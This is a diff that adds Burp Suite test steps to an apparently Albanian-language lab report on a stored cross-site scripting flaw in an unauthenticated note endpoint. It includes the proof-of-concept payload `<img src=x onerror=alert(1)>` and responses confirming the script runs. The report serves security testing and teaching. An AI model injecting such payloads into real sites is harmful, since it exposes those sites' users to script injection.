@@ -49,3 +49,9 @@
 - **Endpoint:** `POST /?rest_route=/lab/v1/note` (ruan) + `GET /?rest_route=/lab/v1/notes` (shfaq). Asnjëri s'kërkon login.
 - **Ndryshimi:** `text=test123<b>` (markues i padëmshëm) → pastaj `text=<img src=x onerror=alert(1)>` (PoC ekzekutimi).
 - **Rezultati i pritur (i sigurt):** shfaqet si tekst, tag-et të enkoduara (`&lt;b&gt;`).
+- **Hapat në Burp (≥5):**
+  1. **Repeater (baseline `/notes`):** `GET notes` → `Content-Type: text/html`, trup `<h3>Notes</h3>` (bosh, pa shënime). ![T9_01_notes_baseline.png](images/T9_01_notes_baseline.png)
+  2. **Repeater (POST markuesi):** `text=test123%3Cb%3E` → `{"ok":true,"count":1}` (u ruajt). ![T9_02_post_marker.png](images/T9_02_post_marker.png)
+  3. **Repeater (rihap `/notes`):** trupi kthen `<div class="note">test123<b>...</div>` — `<b>` **i papërpunuar**, jo i enkoduar. ![T9_03_notes_rendered.png](images/T9_03_notes_rendered.png)
+  4. **Browser i brendshëm:** hap `/notes` → `test123` shfaqet **bold** ⇒ `<b>` u interpretua si HTML aktiv. ![T9_04_browser_bold.png](images/T9_04_browser_bold.png)
+  5. **PoC ekzekutimi:** POST `text=<img src=x onerror=alert(1)>` (`{"ok":true,"count":2}`) → rihap `/notes` në browser → doli **kutia alert "1"** ⇒ JavaScript ekzekutohet. ![T9_05_alert.png](images/T9_05_alert.png)
